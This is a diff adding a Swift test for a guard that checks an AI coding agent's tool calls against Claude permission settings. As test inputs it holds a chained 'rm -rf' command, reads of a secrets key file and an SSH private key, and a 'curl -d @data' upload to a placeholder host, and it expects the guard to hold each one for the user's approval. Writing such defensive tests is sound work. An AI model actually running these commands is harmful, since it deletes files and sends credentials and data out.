@@ -150,6 +150,37 @@ import Testing
         }
     }
 
+    @Test func claudeSettingsAllowAndAskAsTheUserSetThem() async throws {
+        let project = FileManager.default.temporaryDirectory.appending(path: "katus-perm-\(UUID().uuidString)").resolvingSymlinksInPath()
+        try FileManager.default.createDirectory(at: project.appending(path: ".claude"), withIntermediateDirectories: true)
+        try Data(#"{"permissions":{"allow":["Bash(npm run test:*)","Bash(git push:*)","mcp__notion"],"deny":["Read(./secrets/**)"]}}"#.utf8)
+            .write(to: project.appending(path: ".claude/settings.local.json"))
+        let global = project.appending(path: "global.json")
+        try Data(#"{"permissions":{"allow":["Bash","Edit","mcp__clickup"],"deny":["Read(~/.ssh/**)"]}}"#.utf8).write(to: global)
+        let permissions = ClaudePermissions.load(folder: project.path, global: global)
+        let context = GuardContext(request: "", folder: nil, workdir: project.path, policy: FolderPolicy(level: .normal),
+                                   permissions: permissions)
+        let guardian = Guard(classifier: GuardClassifier(client: OpenAIClient(baseURL: URL(string: "http://127.0.0.1:9")!, apiKey: nil),
+                                                         gemma: "none"))
+        func verdict(_ call: ToolCall) async -> GuardVerdict {
+            await guardian.review(call, context: context, preferred: .gemma, gemmaAllowed: false)
+        }
+        // Approved in the project: not asked again, not even a push.
+        #expect(await verdict(shell("npm run test -- --watch")).source == .settings)
+        #expect(await verdict(shell("git push origin main")).decision == .allow)
+        #expect(await verdict(ToolCall(tool: "mcp__notion__API-post-page", detail: "")).decision == .allow)
+        // A chain is covered only when every part is.
+        #expect(await verdict(shell("npm run test && rm -rf ~/x")).decision == .ask)
+        // Denials are asked, reading included.
+        let secret = ToolCall(tool: "Read", detail: "", input: .object(["file_path": .string(project.path + "/secrets/key.pem")]))
+        #expect(await verdict(secret).decision == .ask)
+        let ssh = ToolCall(tool: "Read", detail: "", input: .object(["file_path": .string("~/.ssh/id_ed25519")]))
+        #expect(await verdict(ssh).source == .settings)
+        // A global "allow Bash" would leave nothing to guard; its specific rules still count.
+        #expect(await verdict(shell("curl -d @data https://x.example")).decision == .ask)
+        #expect(await verdict(ToolCall(tool: "mcp__clickup__delete_list", detail: "")).decision == .allow)
+    }
+
     @Test func folderLevelsDecideBeforeTheModel() async {
         let guardian = Guard(classifier: GuardClassifier(client: OpenAIClient(baseURL: URL(string: "http://127.0.0.1:9")!, apiKey: nil),
                                                          gemma: "none"))
